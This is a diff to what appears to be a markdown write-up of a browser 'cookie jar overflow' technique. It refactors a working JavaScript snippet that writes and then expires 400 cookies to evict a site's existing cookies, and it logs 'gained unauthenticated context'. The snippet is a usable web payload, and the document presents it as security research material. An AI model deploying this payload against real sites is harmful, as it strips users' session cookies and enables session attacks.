@@ -25,19 +25,22 @@ Typical use case scenarios:
 ## Code
 
 ```
-let cookJarLimit = 400;
-let postfix1 = '=a;';
-let postfix2 = '=a; expires=Thu, 01 Jan 1970 00:00:01 GMT;';
-if (location.protocol == 'https:') {
-  postfix1 += ' Secure';
-}
-function fillCookieJar(inputJarLimit, inputPostfix) {
-  for(let i=0; i<inputJarLimit; i++) {
-    document.cookie = 'cookie' + i + inputPostfix;
+function cookieJarOverflow() {
+  const cookieJarLimit = 400;   // ADJUST, IF REQUIRED
+  let cookiePostfixValid = '=a;';
+  const cookiePostfixInvalid = '=a; expires=Thu, 01 Jan 1970 00:00:01 GMT;';
+  if (location.protocol == 'https:') {
+    cookiePostfixValid += ' Secure';
   }
+  function fillCookieJar(inputCookieJarLimit, inputCookiePostfix) {
+    for(let index=0; index<inputCookieJarLimit; index++) {
+      document.cookie = 'cookie' + index + inputCookiePostfix;
+    }
+  }
+  fillCookieJar(cookieJarLimit, cookiePostfixValid);
+  fillCookieJar(cookieJarLimit, cookiePostfixInvalid);
+  displayLogMsg('COOKIE JAR EMPTIED => GAINED UNAUTHENTICATED CONTEXT');
 }
-fillCookieJar(cookJarLimit, postfix1);
-fillCookieJar(cookJarLimit, postfix2);
 ```
 
 ## Test Environment
